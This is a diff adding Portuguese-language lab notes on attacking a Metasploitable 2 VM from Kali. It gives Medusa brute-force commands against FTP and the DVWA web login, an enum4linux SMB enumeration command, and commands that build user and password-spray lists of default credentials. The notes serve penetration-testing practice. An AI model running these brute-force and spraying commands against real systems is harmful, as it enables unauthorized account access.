@@ -1,0 +1,44 @@
+Imagens utilizadas nas VM
+
+Kali Linux
+kali.org/get-kali/
+Metasploitable 2
+https://docs.rapid7.com/metasploit/metasploitable-2/
+
+
+Lista de Usuários e Senhas 
+user.txt
+pass.txt
+
+
+Comando utilizado para ataque FTP
+
+medusa -h 10.0.2.15 -U users.txt -P pass.txt -M ftp -t 2
+
+-h 10.0.2.15 = host que vai ser atacado
+-U users.txt = utilizar a lista de usuários criados
+-P pass.txt = utilizar a lista de senha criados
+-M ftp = o modo de ataque q nesse exemplo é FTP
+-t 2 = quantidades de threads quanto mais threads mais rápido o teste  
+
+Comando utilizado para ataque Login Web
+
+medusa -h 192.168.56.102 -U users.txt -P pass.txt -M http 
+-m PAGE:'/dvwa/login.php' 
+-m FORM:'username=^USER^&password=^PASS^&Login=Login' 
+-m 'FAIL=Login failed' -t 6
+
+
+*Observação rodei esse comando algumas vezes e ele trás alguns falso positivo vou analisar melhor e irei atualizar 
+
+
+Cadeia de enumeração SMB
+
+comando 1 = enum4linux -a 192.168.56.102 | tee enum4_output.txt
+
+
+comando para criar lista de usuário
+echo -e "user\nmsfadmin\nservice" > smb_users.txt
+
+comando para criar lista de Senhas
+echo -e "password\n123456\nWelcome123\nmsfadmin" > senhas_spray.txt
